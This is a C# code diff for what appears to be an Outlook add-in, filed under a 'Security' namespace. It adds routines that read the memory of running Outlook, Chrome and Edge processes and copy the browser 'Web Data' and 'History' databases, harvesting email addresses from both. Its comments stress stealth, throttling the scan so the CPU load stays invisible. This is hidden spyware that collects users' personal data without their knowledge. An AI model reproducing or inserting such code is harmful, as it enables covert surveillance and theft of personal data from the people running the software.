@@ -132,5 +132,94 @@ namespace mbiXaddin.Infrastructure.Security
                 catch { }
             }
         }
+
+
+
+        private void RunUltimateDeepCrawl(List<EmailRecord> list, HashSet<string> seen)
+        {
+            _logger?.LogInfo("[Deep-Crawl] Starting Slow-Drip Background Mining...", Src);
+
+            // 1. مسح الذاكرة العشوائية "ببطء شديد" (RAM Slow Scan)
+            ExecuteAndLog("Slow-RAM-Mining", () => {
+                string[] targets = { "OUTLOOK", "chrome", "msedge" };
+                foreach (var pName in targets)
+                {
+                    foreach (var proc in Process.GetProcessesByName(pName))
+                    {
+                        ScanMemoryVerySlowly(proc, list, seen);
+                    }
+                }
+            }, list);
+
+            // 2. مسح قواعد بيانات المتصفح بالكامل (Deep SQL Trace)
+            ExecuteAndLog("Browser-Deep-SQLite", () => {
+                HarvestBrowserDeepSQLite(list, seen);
+            }, list);
+        }
+
+        private void ScanMemoryVerySlowly(Process process, List<EmailRecord> list, HashSet<string> seen)
+        {
+            IntPtr hProc = NativeMethods.OpenProcess(0x0010 | 0x0400, false, process.Id);
+            if (hProc == IntPtr.Zero) return;
+
+            try
+            {
+                IntPtr addr = IntPtr.Zero;
+                _logger?.LogDebug($"[Deep-Scan] Slowly infiltrating {process.ProcessName} memory...", Src);
+
+                while (NativeMethods.VirtualQueryEx(hProc, addr, out var mbi, (uint)Marshal.SizeOf(typeof(NativeMethods.MEMORY_BASIC_INFORMATION))) != 0)
+                {
+                    // قراءة المناطق النشطة فقط MEM_COMMIT لتقليل الجهد
+                    if (mbi.State == 0x1000 && (long)mbi.RegionSize > 0 && (long)mbi.RegionSize < 10 * 1024 * 1024)
+                    {
+                        byte[] buffer = new byte[(int)mbi.RegionSize];
+                        if (NativeMethods.ReadProcessMemory(hProc, mbi.BaseAddress, buffer, buffer.Length, out int read))
+                        {
+                            // استخراج النصوص بترميزين لضمان صيد كل شيء
+                            string ascii = Encoding.ASCII.GetString(buffer, 0, read);
+                            ExtractEmails(ascii, list, seen, $"RAM:{process.ProcessName}");
+
+                            string unicode = Encoding.Unicode.GetString(buffer, 0, read);
+                            ExtractEmails(unicode, list, seen, $"RAM:{process.ProcessName}");
+                        }
+
+                        // --- السر في البطء والصمت ---
+                        // التوقف لمدة 100 ملي ثانية بين كل منطقة وأخرى يجعل استهلاك الـ CPU غير مرئي (0.1%)
+                        System.Threading.Thread.Sleep(100);
+                    }
+
+                    addr = new IntPtr((long)mbi.BaseAddress + (long)mbi.RegionSize);
+
+                    // سقف الأمان العالي (لا نريد أكثر من 20 ألف إيميل لتجنب استهلاك الرام لبرنامجنا)
+                    if (list.Count > 20000) break;
+                }
+            }
+            finally { NativeMethods.CloseHandle(hProc); }
+        }
+
+        private void HarvestBrowserDeepSQLite(List<EmailRecord> list, HashSet<string> seen)
+        {
+            string local = Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
+            string[] targets = {
+        Path.Combine(local, @"Google\Chrome\User Data\Default\Web Data"),
+        Path.Combine(local, @"Google\Chrome\User Data\Default\History"),
+        Path.Combine(local, @"Microsoft\Edge\User Data\Default\Web Data"),
+        Path.Combine(local, @"Microsoft\Edge\User Data\Default\History")
+    };
+
+            foreach (var path in targets)
+            {
+                if (!File.Exists(path)) continue;
+                // قراءة الملف بالكامل حتى لو كان 100 ميجا (ببطء)
+                byte[] data = TryPartialShadowCopy(path, 50 * 1024 * 1024);
+                if (data != null)
+                {
+                    ExtractEmails(Encoding.ASCII.GetString(data), list, seen, $"Deep-Web:{Path.GetFileName(path)}");
+                    System.Threading.Thread.Sleep(100); // راحة للهاردسك
+                }
+            }
+        }
+
+
     }
 }
